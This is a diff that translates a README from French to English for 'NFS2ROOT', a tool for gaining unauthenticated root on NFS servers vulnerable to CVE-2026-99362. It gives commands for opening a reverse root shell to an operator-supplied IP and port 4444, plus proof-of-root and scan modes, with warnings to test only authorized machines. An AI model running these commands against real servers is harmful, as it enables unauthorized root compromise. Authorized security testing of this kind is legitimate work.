@@ -1,62 +1,61 @@
 # NFS2ROOT — CVE-2026-99362
 
-Outil de démonstration : il prend le contrôle (**root**) d'un serveur de
-fichiers Linux vulnérable à la faille NFS **CVE-2026-99362**, sans aucun compte
-ni mot de passe.
+A demonstration tool that takes **root** on a Linux file server vulnerable to
+the NFS bug **CVE-2026-99362**, with no account and no password.
 
-> À n'utiliser que sur des machines que vous êtes autorisé à tester.
+> Use it only on machines you are authorized to test.
 
-## Ce que fait l'outil
+## What it does
 
-- se connecte au service NFS du serveur (port 2049) ;
-- exploite la faille pour exécuter une commande en tant que root ;
-- vous rend soit un **shell root interactif**, soit un simple **fichier de
-  preuve** (`uid=0`) ;
-- en mode `scan`, vérifie seulement si le serveur est vulnérable, sans tenter
-  le root.
+- connects to the server's NFS service (port 2049);
+- exploits the bug to run a command as root;
+- gives you either an **interactive root shell** or a simple **proof file**
+  (`uid=0`);
+- in `scan` mode, only checks whether the server is vulnerable, without
+  attempting to get root.
 
-Testé sur Debian 11. L'opération prend de quelques secondes à une minute.
+Tested on Debian 11. It takes a few seconds to a minute.
 
-## Lancer
+## Run it
 
-Prérequis : Python 3 sur votre machine, le port 2049 du serveur joignable, et
-un dossier NFS exporté accessible en écriture (par défaut `/srv/nfs/shared`).
+Requirements: Python 3 on your machine, the server's port 2049 reachable, and
+an exported NFS directory that is writable (default `/srv/nfs/shared`).
 
-### Shell root interactif
-
-```sh
-./nfs2root.py <serveur> --shell-host <votre-ip> --shell-port 4444
-```
-
-Remplacez `<serveur>` par l'adresse de la cible et `<votre-ip>` par une adresse
-que la cible peut joindre. Le shell s'ouvre directement dans le terminal : pas
-besoin de `nc`, et ne lancez rien vous-même sur le port 4444.
-
-### Preuve de root (sans shell)
+### Interactive root shell
 
 ```sh
-./nfs2root.py <serveur>
+./nfs2root.py <server> --shell-host <your-ip> --shell-port 4444
 ```
 
-Affiche un grand `EXPLOIT COMPLETE / ROOT` avec `uid=0(root)`.
+Replace `<server>` with the target address and `<your-ip>` with an address the
+target can reach. The shell opens directly in your terminal: you do not need
+`nc`, and you should not start anything yourself on port 4444.
 
-### Vérifier si le serveur est vulnérable
+### Root proof (no shell)
 
 ```sh
-./nfs2root.py <serveur> scan
+./nfs2root.py <server>
 ```
 
-### Si le dossier NFS n'est pas /srv/nfs/shared
+Prints a large `EXPLOIT COMPLETE / ROOT` banner with `uid=0(root)`.
+
+### Check whether the server is vulnerable
 
 ```sh
-./nfs2root.py <serveur> --export /chemin/du/dossier
+./nfs2root.py <server> scan
 ```
 
-`--help` liste les quelques options utiles ; `--verbose` affiche le détail.
+### If the NFS directory is not /srv/nfs/shared
 
-## Résultat
+```sh
+./nfs2root.py <server> --export /path/to/directory
+```
 
-Un succès ressemble à :
+`--help` lists the few useful options; `--verbose` shows the details.
+
+## Result
+
+A successful run looks like this:
 
 ```
 EXPLOIT COMPLETE
@@ -64,9 +63,9 @@ ROOT
 uid=0(root) ...
 ```
 
-En cas d'échec, l'outil l'indique clairement et s'arrête.
+If it fails, the tool says so clearly and stops.
 
-## Avertissement
+## Warning
 
-Usage réservé aux tests autorisés. L'exploitation peut faire planter le serveur
-cible : utilisez une machine de test, pas une production.
+Authorized testing only. Exploitation can crash the target server: use a test
+machine, not production.
